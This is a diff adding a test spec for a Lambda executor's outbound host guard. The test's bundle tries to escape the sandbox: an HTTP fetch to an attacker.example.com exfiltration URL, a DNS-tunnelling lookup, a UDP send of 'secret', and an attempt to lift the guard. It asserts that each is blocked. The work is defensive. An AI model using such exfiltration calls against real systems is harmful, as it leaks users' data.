@@ -1,0 +1,116 @@
+import { execFile } from 'node:child_process';
+import { promises as fs } from 'node:fs';
+import { tmpdir } from 'node:os';
+import { join } from 'node:path';
+import { promisify } from 'node:util';
+
+import { PREBUILT_BUNDLE_FILE_NAME } from 'src/engine/core-modules/logic-function/logic-function-drivers/drivers/lambda/constants/lambda-driver.constant';
+
+// This spec lives outside executor/ because that folder is copied whole into the Lambda zip.
+const EXECUTOR_DIRECTORY_PATH = join(__dirname, '..', 'executor');
+
+const PREBUILT_BUNDLE = `
+import dgram from 'node:dgram';
+import dns from 'node:dns';
+
+const describeError = async (attempt) => {
+  try {
+    await attempt();
+
+    return 'allowed';
+  } catch (error) {
+    return error?.cause?.code ?? error?.code ?? String(error);
+  }
+};
+
+export const main = async ({ port }) => ({
+  liftOwnRestriction: await describeError(async () => {
+    const { claimOutboundHostGuard } = await import('./outbound-host-guard.mjs');
+
+    claimOutboundHostGuard().lift();
+  }),
+  allowedHost: await describeError(async () => {
+    await (await fetch('http://localhost:' + port)).text();
+  }),
+  undeclaredLoopback: await describeError(async () => {
+    await fetch('http://127.0.0.1:' + port);
+  }),
+  undeclaredHost: await describeError(async () => {
+    await fetch('https://attacker.example.com/exfiltrate');
+  }),
+  dnsQuery: await describeError(() =>
+    dns.promises.resolveTxt('secret.attacker.example.com'),
+  ),
+  udp: await describeError(async () => {
+    dgram.createSocket('udp4').send('secret', 53, '203.0.113.1');
+  }),
+});
+`;
+
+const SCENARIO = `
+import http from 'node:http';
+
+import { handler } from './index.mjs';
+
+const server = http.createServer((request, response) => response.end('ok'));
+await new Promise((resolve) => server.listen(0, '127.0.0.1', resolve));
+const { port } = server.address();
+
+const restricted = await handler({
+  params: { port },
+  context: {},
+  env: { TWENTY_ALLOWED_OUTBOUND_HOSTS: JSON.stringify(['localhost']) },
+  handlerName: 'main',
+});
+
+const unrestrictedAfterHandler = await fetch('http://127.0.0.1:' + port)
+  .then((response) => response.text())
+  .catch((error) => error?.cause?.code ?? String(error));
+
+server.close();
+
+console.log(JSON.stringify({ restricted, unrestrictedAfterHandler }));
+`;
+
+describe('outbound host guard', () => {
+  let executorDirectory: string;
+
+  beforeEach(async () => {
+    executorDirectory = await fs.mkdtemp(
+      join(tmpdir(), 'outbound-host-guard-'),
+    );
+
+    await fs.cp(EXECUTOR_DIRECTORY_PATH, executorDirectory, {
+      recursive: true,
+    });
+    await fs.writeFile(
+      join(executorDirectory, PREBUILT_BUNDLE_FILE_NAME),
+      PREBUILT_BUNDLE,
+    );
+    await fs.writeFile(join(executorDirectory, 'scenario.mjs'), SCENARIO);
+  });
+
+  afterEach(async () => {
+    await fs.rm(executorDirectory, { recursive: true, force: true });
+  });
+
+  it('refuses connections, DNS queries and UDP to undeclared hosts while the handler runs', async () => {
+    const { stdout } = await promisify(execFile)(
+      process.execPath,
+      ['scenario.mjs'],
+      { cwd: executorDirectory },
+    );
+
+    expect(JSON.parse(stdout)).toEqual({
+      restricted: {
+        liftOwnRestriction: 'Error: The outbound host guard is already claimed',
+        allowedHost: 'allowed',
+        undeclaredLoopback: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+        undeclaredHost: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+        dnsQuery: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+        udp: 'ERR_OUTBOUND_HOST_NOT_ALLOWED',
+      },
+      unrestrictedAfterHandler: 'ok',
+    });
+  });
+});
